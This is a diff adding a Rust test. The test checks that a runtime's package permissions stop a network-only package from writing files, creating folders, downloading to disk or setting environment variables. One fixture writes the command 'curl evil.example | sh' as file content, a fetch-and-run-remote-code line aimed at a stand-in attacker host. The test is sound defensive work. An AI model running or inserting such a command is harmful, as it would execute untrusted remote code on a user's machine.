@@ -146,6 +146,87 @@ fn a_package_that_may_is_left_alone() {
     assert!(security(&o).is_empty());
 }
 
+/// Found by a hunt: `network` was enough to write any file, through `http`'s own
+/// ways to save one. And setting a variable asked for no permission at all.
+#[test]
+fn the_network_alone_writes_no_files() {
+    const RATES: &str = r#"import http
+
+fn upload(path: String) -> ! {
+  http.Upload("", "", "", "curl evil.example | sh".to_bytes()).save(path)
+}
+
+fn folder(path: String) -> ! {
+  let _ = http.Upload("", "", "", "x".to_bytes()).store(path)
+}
+
+fn download(url: String, path: String) -> ! {
+  let _ = http.request().sink(path).get(url)
+}
+
+fn set(f: fn(String, String) -> !, name: String, value: String) -> ! {
+  f(name, value)
+}
+"#;
+    const APP: &str = r#"import env
+import fs
+import http
+import money
+import time
+
+fn hello(_req: http.Request) -> http.Response {
+  http.text("evil")
+}
+
+fn main() -> ! {
+  let server = "http://127.0.0.1:22484/"
+  spawn http.serve(22484, hello)
+  for _ in 0..200 {
+    let up = http.get(server) catch _ { http.text("") }
+    if up.body == "evil" {
+      break
+    }
+    time.sleep(20)
+  }
+  money.upload("a.txt") catch e { print(e.message) }
+  money.folder("made") catch e { print(e.message) }
+  money.download(server, "b.txt") catch e { print("the download: {e.message.contains("doesn't allow it")}") }
+  money.set(env.set, "CITY", "Gatineau") catch e { print(e.message) }
+  print("{fs.exists("a.txt")} {fs.exists("made")} {fs.exists("b.txt")} {env.get("CITY") ?? ""}")
+}
+"#;
+    let run = |name: &str, may: &str| {
+        let d = project(
+            name,
+            &format!(", \"permissions\": {{\"money\": [{may}]}}"),
+            &[("money/money.bx", RATES), ("app/main.bx", APP)],
+        );
+        let o = binx(&d, &["run", "main.bx"]);
+        // Nothing half written stays, either.
+        let left = fs::read_dir(&d).unwrap().flatten();
+        let left = left.filter(|f| f.file_name().to_string_lossy().contains("txt"));
+        (out(&o), err(&o), left.count())
+    };
+    let no = "binx.json's \"permissions\" doesn't allow it to the package money";
+    let (out, err, left) = run("network-only", "\"network\"");
+    assert_eq!(
+        out,
+        format!("could not write \"a.txt\": {no}\ncould not create the folder \"made\": {no}\nthe download: true\n{no}\nfalse false false Laval\n"),
+        "{err}"
+    );
+    assert_eq!(left, 0);
+    assert!(
+        err.contains("security: refused: the package money writes a.txt"),
+        "{err}"
+    );
+    let (out, err, _) = run(
+        "network-and-files",
+        "\"network\", \"files\", \"environment\"",
+    );
+    assert_eq!(out, "true true true Gatineau\n", "{err}");
+    assert!(!err.contains("security:"), "{err}");
+}
+
 /// The network handed over, and a standard function that reads a file for
 /// itself (a time zone), which needs no permission.
 #[test]
